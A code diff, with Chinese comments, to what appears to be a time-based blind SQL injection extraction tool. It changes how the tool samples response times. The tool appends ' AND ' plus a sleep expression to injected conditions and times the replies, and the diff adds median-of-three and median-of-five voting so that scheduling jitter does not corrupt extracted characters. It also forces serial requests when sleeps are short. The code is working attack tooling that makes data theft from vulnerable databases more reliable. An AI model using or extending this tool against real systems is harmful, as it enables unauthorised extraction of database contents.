@@ -35,11 +35,12 @@ class Timed:
         self.base = 0.0
         self._req_lock = threading.Lock()
         # 小睡眠（<0.5s，常见于测试或极快靶场）下 Windows 调度抖动足以翻转单比特；
-        # 这类目标用 2~3 次多数表决保证正确，默认 1~2s 睡眠仍走单次快路径。
+        # 这类目标强制串行，每次提问先取 3 次中位数；若 3 次结果落在阈值两侧
+        # （典型是误码毛刺），再补 2 次取 5 次中位数，默认 1~2s 睡眠仍走单次快路径。
         import re as _re
         ns = _re.findall(r"[\d.]+", getattr(a, "sleep_text", "") or "")
         self.sleep_secs = float(ns[-1]) if ns else 1.0
-        self.reliable = self.sleep_secs < 0.5
+        self.small_sleep = self.sleep_secs < 0.5
 
     def fire(self, payload):
         with self._req_lock:
@@ -80,11 +81,18 @@ class Timed:
         return t
 
     def ask(self, cond):
-        if self.reliable:
-            # 取 3 次耗时的中位数：单次偶发调度毛刺（实测可达 0.3s）不改变判定
-            samples = sorted([self._elapsed(cond), self._elapsed(cond), self._elapsed(cond)])
-            return samples[1] > self.a.threshold
         thr = self.a.threshold
+        if self.small_sleep:
+            # 取 3 次耗时的中位数：单次偶发调度毛刺（实测可达 0.3s）不改变判定；
+            # 若 3 次出现跨界（min <= 阈值 < max）说明可能含毛刺，再补 2 次取 5 次中位数。
+            samples = sorted([self._elapsed(cond), self._elapsed(cond), self._elapsed(cond)])
+            if samples[0] > thr:
+                return True
+            if samples[-1] <= thr:
+                return False
+            samples.extend([self._elapsed(cond), self._elapsed(cond)])
+            samples.sort()
+            return samples[len(samples) // 2] > thr
         t, _ = self.fire(cond + " AND " + self.a.sleep_text)
         # 并发或 Windows 调度下，恰好落在阈值附近的采样最容易翻转：再确认一次；
         # 两次不一致时取三次多数，避免单次抖动把一个字符打错。
@@ -170,7 +178,7 @@ def main():
         hd["Cookie"] = a.cookie
 
     t = Timed(a, hd)
-    if t.reliable and a.workers > 1:
+    if t.small_sleep and a.workers > 1:
         info("睡眠 %.2fs < 0.5s，计时抖动会盖过并发收益：自动改用串行 + 多数表决" % t.sleep_secs)
         a.workers = 1
     sql = a.sql.strip()
